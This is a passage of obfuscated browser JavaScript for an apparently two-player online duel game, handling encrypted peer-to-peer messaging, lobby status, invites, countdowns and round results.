crypto[LL(0x413,'CeMw')][LL(0x6f5,'AORk')+LL(0x2e7,'oSoz')]({'name':LL(0x73c,'56Hy'),'namedCurve':LL(0x726,'CeMw')},!![],[LL(0x5a7,'hu(h')+'y']);return Q=le[LL(0x376,'x4Jd')+'ey'],crypto[LL(0x311,'5HYK')][LL(0x78d,'(X7O')+'y'](LL(0x43d,'ojA2'),le[LL(0x471,'um7D')+'y']);}async function f(le){const LX=L8;try{const lh=await crypto[LX(0x69c,'oSoz')][LX(0x7f2,'@72g')+'y'](LX(0x255,'b7Tk'),le,{'name':LX(0x2c1,'&[uO'),'namedCurve':LX(0x355,'oSoz')},!![],[]);t=await crypto[LX(0x69c,'oSoz')][LX(0x59a,'JETt')+'y']({'name':LX(0x47d,'tBam'),'public':lh},Q,{'name':LX(0x2ba,'L2X0'),'length':0x100},![],U===LX(0x6cf,'*kU(')?[LX(0x57e,'vNyX')]:[LX(0x236,'ojA2')]);}catch{}}async function Y(le){const Ly=L8,lh=await crypto[Ly(0x2b2,'tBam')][Ly(0x808,'CKE%')]({'name':Ly(0x81c,'CeMw'),'iv':new Uint8Array(le['iv'])},t,new Uint8Array(le['d']));return JSON[Ly(0x6b0,'x4Jd')](new TextDecoder()[Ly(0x416,'&[uO')](lh));}function D(le,lh){const Lm=L8;if(le===U){ll(lh);return;}le===Lm(0x38f,'fr@t')&&t?d=d[Lm(0x52a,'um7D')](async()=>{const LA=Lm,la=crypto[LA(0x55c,'Epwz')+LA(0x77a,'&[uO')](new Uint8Array(0xc)),lj=new Uint8Array(await crypto[LA(0x41c,'&[uO')][LA(0x587,'4&a^')]({'name':LA(0x68a,'p@Rv'),'iv':la},t,new TextEncoder()[LA(0x3e7,'(*e2')](JSON[LA(0x74e,'jAZw')+'y'](lh))));if(o&&o[LA(0x452,'&[uO')])o[LA(0x2ad,')FFq')]({'to':le,'e':0x1,'iv':[...la],'d':[...lj]});})[Lm(0x37e,'IgL3')](()=>{}):d=d[Lm(0x798,'(4Sj')](()=>{const Ls=Lm;if(o&&o[Ls(0x589,'T#Qe')])o[Ls(0x408,'x4Jd')]({'to':le,'m':lh});})[Lm(0x34b,'vNyX')](()=>{});}function C(){const Lc=L8;clearTimeout(B),p();if(o){try{o[Lc(0x639,'epoH')]();}catch{}o=null;}if(r){try{r[Lc(0x2d4,'&[uO')]();}catch{}r=null;}}function u(){const Lr=L8;if(!r||r[Lr(0x621,'@72g')+'d']||o&&o[Lr(0x6bb,'XqHP')])return;const le=r[Lr(0x3f0,'GCsl')](c,{'reliable':!![]});o=le,le['on'](Lr(0x3b8,'1yR3'),async()=>{const Lo=Lr;v({'k':'hi','name':U});const lh=await w();v({'k':'pk','pub':lh}),O('on',Lo(0x2c3,'(X7O')),G(),M();}),le['on'](Lr(0x295,'ojA2'),()=>{o===le&&(o=null,P());}),le['on'](Lr(0x34d,'fr@t'),()=>{});}function K(le){clearTimeout(B),B=setTimeout(u,le);}function P(){const LU=L8;p();const le=R;z&&(z[LU(0x4ec,'XqHP')](),z=null);W=![],R=![],N=![];if(le)ll({'t':LU(0x76d,'OsLJ')+LU(0x356,'Epwz'),'name':Z()});else G();if(U===LU(0x58b,'*kU('))K(0xfa0);}function S(le){const Lg=L8;o=le;const lh=async()=>{const LH=L;v({'k':'hi','name':U});const la=await w();v({'k':'pk','pub':la}),O('on',LH(0x380,'f[vm')),G();};if(le[Lg(0x287,'berh')])lh();else le['on'](Lg(0x214,'56Hy'),lh);le['on'](Lg(0x5ca,'GCsl'),()=>{o===le&&(o=null,P());}),le['on'](Lg(0x328,'*M7y'),()=>{}),le['on'](Lg(0x251,'8ZgV'),la=>E(la));}async function E(le){const LW=L8;if(!le||typeof le!==LW(0x5f2,'4&a^'))return;if(le['k'])return q(le);if(le['e']){if(!t)return;try{le={'to':le['to'],'m':await Y(le)};}catch{return;}}if(le['to']&&le['to']!==U)return;const lh=le['m']!==undefined?le['m']:le;if(lh['t']===LW(0x6ee,'*M7y')){if(W&&z)z[LW(0x64b,')FFq')](Z(),lh['a'],lh['v']);}else{if(lh['t']===LW(0x360,'CKE%')){if(W&&z)z[LW(0x2ed,'@&Oe')]();}else ll(lh);}}function q(le){const Lz=L8;switch(le['k']){case'hi':G();break;case'pk':f(le[Lz(0x392,'jAZw')]);break;case Lz(0x6fb,'*kU('):N=!!le['v'],G();break;case Lz(0x484,'OsLJ'):l6(Z());break;case Lz(0x5b9,'AORk'):clearTimeout(I),j[Lz(0x393,'Epwz')+Lz(0x245,'AORk')][Lz(0x739,'AORk')+'t'][Lz(0x22d,'x4Jd')](Lz(0x306,'GCsl')),h(!![]);break;case Lz(0x787,'$O[x'):clearTimeout(I),F(''[Lz(0x3bb,'epoH')](Z(),Lz(0x2cd,'p@Rv')+'d.'));break;case Lz(0x7ea,'ojA2'):clearTimeout(I),F(Lz(0x3d4,'L2X0')+Lz(0x45e,'jAZw'));break;case Lz(0x2f3,'T#Qe'):v({'k':Lz(0x5ec,'1yR3'),'t':le['t'],'now':Date[Lz(0x659,'56Hy')]()});break;case Lz(0x54e,'*M7y'):{const lh=Date[Lz(0x809,'1yR3')]()-le['t'];H=le[Lz(0x2e3,'AORk')]-le['t']-lh/0x2;break;}default:break;}}function M(){const LR=L8;p(),v({'k':LR(0x4a9,'Epwz'),'t':Date[LR(0x777,'6d(!')]()}),b=setInterval(()=>v({'k':LR(0x6e8,'CKE%'),'t':Date[LR(0x2a3,'mK3K')]()}),0xbb8);}function p(){if(b)clearInterval(b);b=null;}function G(){const LN=L8;if(!U)return;const le=!!(o&&o[LN(0x592,'(X7O')]);l4([{'name':LN(0x45c,'epoH'),'online':U===LN(0x321,'b7Tk')?!![]:le,'busy':U===LN(0x48d,'x4Jd')?R:N},{'name':LN(0x3ad,'jAZw'),'online':U===LN(0x283,'f[vm')?!![]:le,'busy':U===LN(0x5f4,'XqHP')?R:N}]);}function e(){const LB=L8;v({'k':LB(0x2b3,'*M7y')}),F((LB(0x49e,'CeMw')+LB(0x6ae,'(X7O'))[LB(0x30b,'50$x')](Z(),'…')),clearTimeout(I),I=setTimeout(()=>{const Lb=LB;F(Lb(0x682,'JETt')+Lb(0x806,'p@Rv')),v({'k':Lb(0x465,'CKE%')});},0x7530);}function h(le){const LI=L8;W=le,R=!![],N=!![],v({'k':LI(0x634,')FFq'),'v':!![]}),G(),l7(LI(0x6a0,'um7D')),j[LI(0x2fe,'b7Tk')+LI(0x7c7,'GCsl')][LI(0x553,'1yR3')+'t'][LI(0x414,'vNyX')](LI(0x370,'IgL3')),a(LI(0x331,'jAZw'))[LI(0x438,'hu(h')+LI(0x50d,'$na7')]='0',a(LI(0x20c,'*kU('))[LI(0x259,'OsLJ')+LI(0x6aa,'(*e2')]='0',lA(0x0,![]),W?(p(),z=new GameEngine(D),z[LI(0x5b6,'(4Sj')]()):M();}const a=le=>document[L8(0x72f,'x4Jd')+L8(0x6f8,'56Hy')](le),j={'lobby':a(L8(0x4cd,'$O[x')),'duel':a(L8(0x4ca,'CeMw')),'conn':a(L8(0x3a2,'56Hy')),'connText':a(L8(0x4b1,'$na7')+'t'),'identity':a(L8(0x559,'oSoz')+L8(0x3ba,'(4Sj')),'playersArea':a(L8(0x687,'hu(h')+L8(0x7dd,'berh')),'lobbyStatus':a(L8(0x27f,'fr@t')+L8(0x3ed,')uWI')),'segP':a(L8(0x4bf,'ojA2')),'segA':a(L8(0x5fe,'Pk0w')),'codeRow':a(L8(0x493,'8ZgV')),'codeInput':a(L8(0x4b5,'&[uO')+'ut'),'connect':a(L8(0x43a,'GCsl')+L8(0x281,'1yR3')),'headerScore':a(L8(0x5e3,'1yR3')+L8(0x41b,'4&a^')),'hsP':a(L8(0x21c,'L2X0')),'hsA':a(L8(0x3d1,'b7Tk')),'roundLabel':a(L8(0x383,'$O[x')+L8(0x73a,'berh')),'gameName':a(L8(0x405,'epoH')+'e'),'seriesProgress':a(L8(0x7c5,'(X7O')+L8(0x3e1,'@72g')),'inviteOverlay':a(L8(0x4de,'GCsl')+L8(0x345,'dvqX')),'inviteTitle':a(L8(0x554,'6d(!')+L8(0x36b,'ojA2')),'toasts':a(L8(0x6cc,'CKE%')),'lineup':a(L8(0x4b4,'JETt'))},T=[L8(0x36a,'@&Oe')+'tz',L8(0x527,'@72g')+L8(0x379,'L2X0'),L8(0x4f0,'8ZgV')+L8(0x502,'hv7Z'),L8(0x4ae,'dvqX')+L8(0x424,'x4Jd'),L8(0x294,'5HYK')+L8(0x38e,'hv7Z'),L8(0x582,'GCsl')+'ak',L8(0x39b,'T#Qe')+L8(0x7d0,'@&Oe'),L8(0x43e,'5HYK')+L8(0x238,'vNyX'),L8(0x635,'@&Oe')+L8(0x7eb,'CKE%'),L8(0x4c4,'@&Oe')+'ss'];j[L8(0x793,'oSoz')][L8(0x31e,'(*e2')+L8(0x5d5,'oSoz')]=T[L8(0x57a,'dvqX')]((le,lh)=>''[L8(0x6da,'fr@t')](lh+0x1,'.\x20')[L8(0x415,'(*e2')](le))[L8(0x507,'50$x')](L8(0x6a4,'$na7'));function F(le,lh=![]){const Ld=L8,la=document[Ld(0x47c,'$na7')+Ld(0x40c,'$O[x')](Ld(0x720,')uWI'));la[Ld(0x4cc,'berh')+'e']=Ld(0x6d6,'@&Oe')+(lh?Ld(0x543,'mK3K'):''),la[Ld(0x55f,'AORk')+Ld(0x563,'JETt')]=le,j[Ld(0x36c,'JETt')][Ld(0x263,'@&Oe')+Ld(0x758,'Epwz')](la),setTimeout(()=>la[Ld(0x4aa,'tBam')](),0xe10);}function O(le,lh){const LQ=L8;j[LQ(0x6e4,'$O[x')][LQ(0x59c,'Pk0w')+'e']=LQ(0x219,'56Hy')+le,j[LQ(0x77b,'T)BL')][LQ(0x438,'hu(h')+LQ(0x7d4,'fr@t')]=lh;}function V(le){const Lt=L8;g=le,j[Lt(0x3a0,'hu(h')][Lt(0x539,'hu(h')+'e']=le===Lt(0x524,'CeMw')?Lt(0x62b,')uWI'):'',j[Lt(0x254,'CeMw')][Lt(0x23d,'epoH')+'e']=le===Lt(0x3ad,'jAZw')?Lt(0x6c7,'CKE%'):'',j[Lt(0x7dc,'vNyX')][Lt(0x7e5,'epoH')+'t'][Lt(0x24f,'jAZw')](Lt(0x34f,'fr@t'),le!==Lt(0x7ab,'6d(!')),j[Lt(0x745,'Epwz')+Lt(0x371,'tBam')][Lt(0x65b,'x4Jd')+Lt(0x1ed,'56Hy')]='';if(le===Lt(0x7b3,'5HYK'))j[Lt(0x33c,'GCsl')+'t'][Lt(0x5e7,'50$x')]();}j[L8(0x375,'AORk')][L8(0x5de,'OsLJ')]=()=>V(L8(0x524,'CeMw')),j[L8(0x504,'x4Jd')][L8(0x666,'ojA2')]=()=>V(L8(0x435,'dvqX')),j[L8(0x4a0,'L2X0')][L8(0x3cb,'Pk0w')]=()=>{const LJ=L8;if(!g){j[LJ(0x669,'hu(h')+LJ(0x5d3,'$na7')][LJ(0x43c,'hv7Z')+LJ(0x5a6,'*kU(')]=LJ(0x49a,'JETt')+LJ(0x695,'T)BL')+LJ(0x220,'CeMw');return;}if(g===LJ(0x201,')FFq')&&!j[LJ(0x216,'CeMw')+'t'][LJ(0x7e7,'p@Rv')][LJ(0x4e8,'(4Sj')]()){j[LJ(0x745,'Epwz')+LJ(0x2f4,'&[uO')][LJ(0x2ef,'Epwz')+LJ(0x47a,'jAZw')]=LJ(0x2f1,'T)BL')+LJ(0x38d,'b7Tk')+LJ(0x2ec,'oSoz');return;}if(Date[LJ(0x49b,'L2X0')]()<l0){j[LJ(0x669,'hu(h')+LJ(0x31d,'(X7O')][LJ(0x7d3,'(X7O')+LJ(0x47a,'jAZw')]=LJ(0x5e5,'*M7y')+LJ(0x4ee,'56Hy')+LJ(0x492,'Epwz')+'\x20'+Math[LJ(0x22b,'hv7Z')]((l0-Date[LJ(0x49b,'L2X0')]())/0x3e8)+'s.';return;}l1(g,j[LJ(0x488,'*kU(')+'t'][LJ(0x7a4,'OsLJ')][LJ(0x3c3,'Epwz')]());};let x=0x0,l0=0x0;function l1(le,lh){const Li=L8;if(le===Li(0x812,'8ZgV')&&X(s,A)!==lh){x++;x>=0x5&&(l0=Date[Li(0x2bc,'yznh')]()+0xea60,x=0x0);j[Li(0x2d6,'8ZgV')+Li(0x51c,'@72g')][Li(0x398,'p@Rv')+Li(0x796,'4&a^')]=Li(0x428,'JETt')+Li(0x305,'5HYK')+Li(0x52f,'um7D')+Li(0x288,'epoH');return;}j[Li(0x669,'hu(h')+Li(0x41f,'berh')][Li(0x65f,'GCsl')+Li(0x80a,'IgL3')]=Li(0x4e2,')FFq')+Li(0x609,'dvqX'),U=le,C(),H=0x0,W=![],z=null,R=![],N=![],t=null,Q=null;try{r=le===Li(0x32a,'hu(h')?new Peer(c):new Peer();}catch{j[Li(0x4a7,'oSoz')+Li(0x538,'Epwz')][Li(0x268,'dvqX')+Li(0x307,'AORk')]=Li(0x44b,'epoH')+Li(0x70f,'jAZw')+Li(0x313,'$O[x')+Li(0x4e7,'ojA2'),U=null;return;}r['on'](Li(0x4c3,'um7D'),()=>{const Ln=Li;O('on',Ln(0x37a,'berh')),j[Ln(0x29d,'5HYK')+Ln(0x599,'T)BL')][Ln(0x63d,'$O[x')+Ln(0x7d5,'dvqX')]='',j[Ln(0x77f,'T)BL')][Ln(0x2a7,'CKE%')+'t'][Ln(0x7ca,'@72g')](Ln(0x306,'GCsl')),j[Ln(0x74a,'yznh')+Ln(0x786,'yznh')][Ln(0x3c0,'L2X0')+'t'][Ln(0x71d,'jAZw')](Ln(0x515,'T)BL')),l2(),G();if(le===Ln(0x57d,'hu(h'))u();}),r['on'](Li(0x5a4,'XqHP')+'on',la=>{const LZ=Li;if(o&&o[LZ(0x6b1,'CKE%')]&&o!==la){try{la[LZ(0x511,'*M7y')]();}catch{}return;}S(la);}),r['on'](Li(0x6dc,'AORk'),la=>{const Lv=Li,lj=la&&la[Lv(0x209,'tBam')];if(lj===Lv(0x757,')FFq')+Lv(0x34a,'fr@t'))j[Lv(0x2a2,'mK3K')+Lv(0x628,')uWI')][Lv(0x267,'8ZgV')+Lv(0x611,'GCsl')]=Lv(0x7e4,'IgL3')+Lv(0x26d,'epoH')+Lv(0x34c,'CKE%')+Lv(0x7fd,'(*e2')+Lv(0x64e,'Epwz')+Lv(0x7e9,'um7D'),C(),U=null,O(Lv(0x378,'4&a^'),Lv(0x7ec,'L2X0')),j[Lv(0x6f9,'*kU(')][Lv(0x5bc,'hu(h')+'t'][Lv(0x2bd,'berh')](Lv(0x2b9,'Pk0w')),j[Lv(0x6f4,'berh')+Lv(0x261,'4&a^')][Lv(0x5e6,'mK3K')+'t'][Lv(0x20b,'mK3K')](Lv(0x723,'8ZgV'));else{if(lj===Lv(0x7b2,'(*e2')+Lv(0x4d7,'fr@t'))U===Lv(0x265,'epoH')&&(G(),K(0x2710));else(lj===Lv(0x783,'$O[x')||lj===Lv(0x817,'$O[x')+Lv(0x241,'XqHP'))&&(F(Lv(0x774,'hu(h')+Lv(0x499,'yznh')+Lv(0x359,'jAZw')+Lv(0x778,'$na7')+Lv(0x3af,'yznh'),!![]),O(Lv(0x3f2,'yznh'),Lv(0x594,'ojA2')));}}),r['on'](Li(0x641,'L2X0')+Li(0x437,')FFq'),()=>{const Lk=Li;try{r[Lk(0x5f0,'Epwz')+'t']();}catch{}});}j[L8(0x545,'JETt')+'t'][L8(0x46b,'(*e2')+L8(0x48f,'@72g')](L8(0x4a5,'hv7Z'),le=>{const Lw=L8;if(le[Lw(0x4e4,'JETt')]===Lw(0x66b,'(X7O'))j[Lw(0x353,'*kU(')][Lw(0x607,'jAZw')]();});function l2(){const Lf=L8;a(Lf(0x293,'IgL3'))[Lf(0x3c0,'L2X0')+'t'][Lf(0x317,'um7D')](Lf(0x672,')uWI'),U!==Lf(0x717,'L2X0')),a(Lf(0x6bc,'1yR3'))[Lf(0x60e,'hv7Z')+'t'][Lf(0x6ea,'AORk')](Lf(0x541,'5HYK'),U!==Lf(0x421,'um7D'));}let l3=null;function l4(le){const LY=L8;l3=le;for(const lh of le){const la=a(LY(0x26a,'50$x')+(lh[LY(0x703,'berh')]===LY(0x7b3,'5HYK')?'p':'a')),lj=a(LY(0x68f,'tBam')+(lh[LY(0x1f2,'AORk')]===LY(0x578,'(X7O')?'p':'a'));la[LY(0x5ce,'CKE%')+'e']=LY(0x53e,'6d(!')+LY(0x663,'5HYK')+(lh[LY(0x776,'(X7O')]?LY(0x2eb,'um7D'):lh[LY(0x2ff,'hu(h')]?LY(0x2af,'T#Qe'):''),la[LY(0x3bd,'hv7Z')+LY(0x56c,'OsLJ')][LY(0x613,'$na7')+LY(0x450,'XqHP')]=lh[LY(0x347,'f[vm')]?LY(0x27d,'um7D')+'l':lh[LY(0x3db,'um7D')]?LY(0x810,'&[uO'):LY(0x7c6,'T)BL');const lT=le[LY(0x4d8,'1yR3')](lO=>lO[LY(0x74b,'&[uO')]!==lh[LY(0x6dd,'XqHP')]),lF=U&&U!==lh[LY(0x401,'yznh')]&&lh[LY(0x7c2,'AORk')]&&!lh[LY(0x28d,'tBam')]&&lT&&lT[LY(0x3f8,'fr@t')]&&!lT[LY(0x43f,'dvqX')];lj[LY(0x467,'@&Oe')+'t'][LY(0x530,'4&a^')](LY(0x725,'*kU('),!(U&&lh[LY(0x51d,'IgL3')]&&!lh[LY(0x775,'5HYK')])),lj[LY(0x21f,'dvqX')]=!lF,lj[LY(0x569,'AORk')]=()=>e();}}let l5=null;function l6(le){const LD=L8;l5=le,j[LD(0x79a,'oSoz')+LD(0x630,'IgL3')][LD(0x3f1,'f[vm')+LD(0x5ea,'tBam')]=''[LD(0x271,'*M7y')](le,LD(0x3a6,'b7Tk')+LD(0x269,'T)BL')),j[LD(0x719,'50$x')+LD(0x74c,'tBam')][LD(0x3c0,'L2X0')+'t'][LD(0x689,')uWI')](LD(0x62c,'AORk'));}a(L8(0x468,'5HYK')+L8(0x473,'JETt'))[L8(0x4ba,'hv7Z')]=()=>{const LC=L8;j[LC(0x4f8,'CKE%')+LC(0x5f6,'@72g')][LC(0x319,'berh')+'t'][LC(0x369,'50$x')](LC(0x3b3,'f[vm')),clearTimeout(I),v({'k':LC(0x510,'@72g'),'name':U}),h(![]);},a(L8(0x5f5,'oSoz')+L8(0x338,'hu(h'))[L8(0x780,'@72g')]=()=>{const Lu=L8;j[Lu(0x7c0,'hu(h')+Lu(0x316,'berh')][Lu(0x755,'&[uO')+'t'][Lu(0x769,'CeMw')](Lu(0x6ac,'$na7')),clearTimeout(I),v({'k':Lu(0x299,'T#Qe')});};function l7(le){const LK=L8;j[LK(0x215,'4&a^')][LK(0x280,'*kU(')+'t'][LK(0x7d2,'dvqX')](LK(0x23f,'JETt'),le!==LK(0x3d9,')FFq')),j[LK(0x212,'Epwz')][LK(0x508,'(X7O')+'t'][LK(0x3c4,'&[uO')](LK(0x7cd,'L2X0'),le!==LK(0x6a0,'um7D')),j[LK(0x3d6,'AORk')+LK(0x4c1,'AORk')][LK(0x7e8,'b7Tk')+'t'][LK(0x346,'Epwz')](LK(0x789,')FFq'),le!==LK(0x23a,'CKE%'));}function l8(le){const LP=L8;document[LP(0x6b7,'8ZgV')+LP(0x2b5,'yznh')](LP(0x228,'*kU(')+'ew')[LP(0x458,'*M7y')](la=>la[LP(0x71c,'um7D')+'t'][LP(0x350,'(X7O')](LP(0x690,'4&a^')));const lh=a(LP(0x239,'JETt')+le);if(lh)lh[LP(0x7e5,'epoH')+'t'][LP(0x80b,'ojA2')](LP(0x5ff,')FFq'));}function l9(le){const LS=L8,lh=a(LS(0x528,'berh')+LS(0x3e2,'x4Jd')+'y'),la=a(LS(0x37b,')uWI')+'m');lh[LS(0x5d1,'JETt')+'t'][LS(0x676,'50$x')](LS(0x723,'8ZgV')),clearInterval(n);const lj=()=>{const LE=LS,lT=Date[LE(0x200,'@&Oe')]()+H,lF=le-lT,lO=Math[LE(0x6b3,'(X7O')](lF/0x3e8);la[LE(0x613,'$na7')+LE(0x6d4,'*M7y')]=lO>0x0?String(lO):'GO',lF<=-0x190&&(clearInterval(n),lh[LE(0x445,'50$x')+'t'][LE(0x4b6,'GCsl')](LE(0x69e,'um7D')));};lj(),n=setInterval(lj,0x64);}function ll(le){const Lq=L8;switch(le['t']){case Lq(0x6fe,'(4Sj'):H=le[Lq(0x7f9,'p@Rv')]-Date[Lq(0x638,'hv7Z')]();break;case Lq(0x3c1,'4&a^'):l4(le[Lq(0x248,'$O[x')]);break;case Lq(0x4fa,'yznh')+Lq(0x506,'dvqX'):l6(le[Lq(0x298,'(4Sj')]);break;case Lq(0x6e0,'4&a^')+Lq(0x39d,'5HYK'):F(''[Lq(0x4fb,'oSoz')](le[Lq(0x4d6,'OsLJ')],Lq(0x66f,'&[uO')+'d.'));break;case Lq(0x7af,'dvqX')+Lq(0x423,'(*e2'):F(''[Lq(0x2f0,'Epwz')](le[Lq(0x816,'6d(!')],Lq(0x67e,'jAZw')+Lq(0x724,'OsLJ'))),j[Lq(0x2c8,'4&a^')+Lq(0x5f6,'@72g')][Lq(0x516,'yznh')+'t'][Lq(0x384,'berh')](Lq(0x6e5,'CeMw'));break;case Lq(0x6f7,'um7D')+Lq(0x7f0,'@&Oe'):F(Lq(0x5c1,'fr@t')+Lq(0x742,'*M7y'));break;case Lq(0x284,'XqHP'):F(le[Lq(0x72b,'@72g')],!![]);break;case Lq(0x5db,'dvqX')+'rt':l7(Lq(0x27b,'(*e2')),j[Lq(0x645,'50$x')+Lq(0x729,'hv7Z')][Lq(0x457,'f[vm')+'t'][Lq(0x2bd,'berh')](Lq(0x42d,'ojA2')),a(Lq(0x348,'56Hy'))[Lq(0x469,'50$x')+Lq(0x626,'@72g')]='0',a(Lq(0x372,'p@Rv'))[Lq(0x65b,'x4Jd')+Lq(0x579,'berh')]='0',lA(0x0,![]);break;case Lq(0x381,'Pk0w')+Lq(0x529,'Epwz'):J=le,i=le[Lq(0x751,'XqHP')];if(le[Lq(0x597,'berh')]!=='SD')lA(le[Lq(0x42e,'(4Sj')]-0x1,![]);j[Lq(0x6e6,'tBam')+'el'][Lq(0x469,'50$x')+Lq(0x6f0,'p@Rv')]=le[Lq(0x51b,'5HYK')]==='SD'?Lq(0x542,'CKE%')+Lq(0x3da,'dvqX'):Lq(0x1ff,'Pk0w')[Lq(0x5df,'berh')](le[Lq(0x4ac,'6d(!')],Lq(0x7be,'@&Oe'))[Lq(0x258,'T)BL')](le[Lq(0x6c0,'XqHP')]),j[Lq(0x5dd,'AORk')][Lq(0x53d,'@72g')+Lq(0x658,'hv7Z')]=le[Lq(0x3a8,'(4Sj')][Lq(0x75c,'vNyX')],l8(le[Lq(0x558,'oSoz')]['id']),lc(le[Lq(0x73f,'50$x')]['id'],le),l9(le[Lq(0x6ec,'oSoz')]);break;case'go':clearInterval(n),a(Lq(0x651,'hv7Z')+Lq(0x693,'@&Oe')+'y')[Lq(0x518,'56Hy')+'t'][Lq(0x24b,'CKE%')](Lq(0x61c,'CKE%'));le[Lq(0x235,'1yR3')]&&(i=le[Lq(0x400,'CKE%')],ls(le[Lq(0x53a,'IgL3')]));break;case Lq(0x6c9,'5HYK'):i=le[Lq(0x400,'CKE%')],ls(le[Lq(0x25a,'Pk0w')]);break;case Lq(0x448,'@&Oe')+'t':lf(le);break;case Lq(0x2d1,'f[vm'):lK(le);break;case Lq(0x644,'56Hy')+'d':lX(le);break;case Lq(0x2a4,'(4Sj')+Lq(0x5cb,'*M7y'):F(Lq(0x2e0,'hv7Z')+Lq(0x50f,'b7Tk'));break;case Lq(0x65d,'T#Qe')+'nd':lm(le);break;case Lq(0x360,'CKE%'):F(Lq(0x668,')uWI')),a(Lq(0x7f1,'T)BL')+Lq(0x345,'dvqX'))[Lq(0x755,'&[uO')+'t'][Lq(0x5b4,')FFq')](Lq(0x4b8,'dvqX')),a(Lq(0x62e,'x4Jd'))[Lq(0x28f,'56Hy')+Lq(0x270,'hu(h')]='0',a(Lq(0x574,'@72g'))[Lq(0x5e2,'XqHP')+Lq(0x5a6,'*kU(')]='0',lA(0x0,![]);break;case Lq(0x289,'hv7Z')+Lq(0x7ba,'JETt'):F(''[Lq(0x3bb,'epoH')](le[Lq(0x807,'1yR3')],Lq(0x654,'f[vm')+Lq(0x760,'b7Tk')),!![]),lL();break;default:break;}}function lL(){const LM=L8;l7(LM(0x2b6,'6d(!')),j[LM(0x6f4,'berh')+LM(0x6e7,')FFq')][LM(0x467,'@&Oe')+'t'][LM(0x532,')FFq')](LM(0x723,'8ZgV')),j[LM(0x57c,'@&Oe')][LM(0x656,'dvqX')+'t'][LM(0x420,'Epwz')](LM(0x23f,'JETt')),a(LM(0x591,'CeMw')+LM(0x519,'56Hy'))[LM(0x2ca,'*M7y')+'t'][LM(0x6ba,'XqHP')](LM(0x515,'T)BL')),a(LM(0x686,'$O[x')+LM(0x754,'L2X0'))[LM(0x7e5,'epoH')+'t'][LM(0x5b4,')FFq')](LM(0x648,'epoH')),a(LM(0x3ee,'1yR3')+LM(0x390,'yznh'))[LM(0x656,'dvqX')+'t'][LM(0x20b,'mK3K')](LM(0x3fc,'vNyX')),clearInterval(n),a(LM(0x54b,'oSoz')+LM(0x366,'5HYK')+'y')[LM(0x5e6,'mK3K')+'t'][LM(0x22d,'x4Jd')](LM(0x728,'4&a^')),lU(),lw(),R=![],N=![],v({'k':LM(0x304,'L2X0'),'v':![]}),G();}function lX(le){const Lp=L8,lh=a(Lp(0x78b,'T#Qe')+Lp(0x354,'fr@t')),la=a(Lp(0x39c,'56Hy')+Lp(0x44f,'5HYK')),lj=a(Lp(0x56d,'f[vm')+'b'),lT=a(Lp(0x60c,'50$x')+Lp(0x5ab,'T#Qe'));a(Lp(0x6fc,'oSoz'))[Lp(0x398,'p@Rv')+Lp(0x80a,'IgL3')]=le[Lp(0x5d7,'ojA2')][Lp(0x69d,'tBam')],a(Lp(0x3d1,'b7Tk'))[Lp(0x7b9,'CKE%')+Lp(0x442,')uWI')]=le[Lp(0x309,')FFq')][Lp(0x35e,'CKE%')];if(le[Lp(0x262,'hv7Z')])la[Lp(0x1fb,')FFq')+Lp(0x270,'hu(h')]=Lp(0x3c9,'epoH')+Lp(0x286,'berh'),lj[Lp(0x77d,'jAZw')+Lp(0x2de,'Pk0w')]=le[Lp(0x4ad,'x4Jd')]&&le[Lp(0x7ae,'4&a^')][Lp(0x632,'$na7')]?Lp(0x26c,'5HYK')[Lp(0x351,'jAZw')](le[Lp(0x290,'hv7Z')][Lp(0x525,')FFq')]):Lp(0x46e,'8ZgV')+Lp(0x2dd,'CeMw')+'.';else le[Lp(0x615,'@&Oe')]?(la[Lp(0x2ef,'Epwz')+Lp(0x270,'hu(h')]=''[Lp(0x2d7,'hv7Z')](le[Lp(0x818,'ojA2')],Lp(0x575,'$O[x')+Lp(0x4c5,'1yR3')),la[Lp(0x814,'jAZw')][Lp(0x463,'hv7Z')]=le[Lp(0x339,'6d(!')]===Lp(0x6f3,'IgL3')?Lp(0x217,'AORk')+Lp(0x2c2,'(*e2'):Lp(0x5a2,'ojA2')+Lp(0x3f4,'56Hy'),lj[Lp(0x498,'b7Tk')+Lp(0x307,'AORk')]=Lp(0x2f5,'IgL3')[Lp(0x5f1,'tBam')](le[Lp(0x225,'8ZgV')][Lp(0x69d,'tBam')],Lp(0x25c,'(4Sj'))[Lp(0x5f1,'tBam')](le[Lp(0x6b6,'CeMw')][Lp(0x35e,'CKE%')])):(la[Lp(0x7b9,'CKE%')+Lp(0x307,'AORk')]=Lp(0x665,'4&a^')+Lp(0x2fa,')FFq'),lj[Lp(0x272,'mK3K')+Lp(0x53f,'ojA2')]=Lp(0x2f5,'IgL3')[Lp(0x285,'IgL3')](le[Lp(0x4b7,'XqHP')][Lp(0x7d9,'oSoz')],Lp(0x300,'OsLJ'))[Lp(0x2d7,'hv7Z')](le[Lp(0x6c4,'tBam')][Lp(0x7fa,'$O[x')]));lT[Lp(0x267,'8ZgV')+Lp(0x52b,'1yR3')]=ly(le[Lp(0x485,'CeMw')]),lh[Lp(0x7a9,')FFq')+'t'][Lp(0x5d0,'p@Rv')](Lp(0x6ff,'6d(!')),setTimeout(()=>lh[Lp(0x629,')uWI')+'t'][Lp(0x204,'T#Qe')](Lp(0x3cc,'Epwz')),0xc80);}function ly(le){const LG=L8;if(!le)return'';const lh=[];if(le[LG(0x7a5,'JETt')])lh[LG(0x474,'IgL3')](LG(0x765,'*kU(')[LG(0x249,'Pk0w')](le[LG(0x522,'5HYK')]));if(le[LG(0x5b7,'oSoz')])lh[LG(0x5fa,'(4Sj')](LG(0x54c,'XqHP')[LG(0x623,'*kU(')](le[LG(0x6c5,'CKE%')]));if(le[LG(0x54f,'f[vm')])lh[LG(0x2e1,'L2X0')](LG(0x2db,'GCsl')[LG(0x28e,'L2X0')](le[LG(0x5a0,'$na7')][LG(0x21a,'5HYK')](la=>[LG(0x4a4,'um7D'),LG(0x735,'b7Tk'),LG(0x30a,'@&Oe'),LG(0x1f5,'hv7Z'),LG(0x3cd,'@&Oe'),LG(0x707,'Epwz')][la])[LG(0x332,'mK3K')](',\x20')));if(le[LG(0x767,')FFq')])lh[LG(0x243,'T#Qe')]((LG(0x3b5,'@&Oe')+'\x20')[LG(0x478,'GCsl')](le[LG(0x61d,'vNyX')][LG(0x6f6,'$na7')]?.[LG(0x6bd,'6d(!')](0x2),LG(0x3cf,'vNyX'))[LG(0x431,'p@Rv')](le[LG(0x62a,'hu(h')][LG(0x5e8,'mK3K')]?.[LG(0x788,'56Hy')](0x2)));if(le[LG(0x48b,'berh')]!==undefined)lh[LG(0x740,'50$x')]((LG(0x218,'yznh')+'\x20')[LG(0x431,'p@Rv')](le[LG(0x671,'50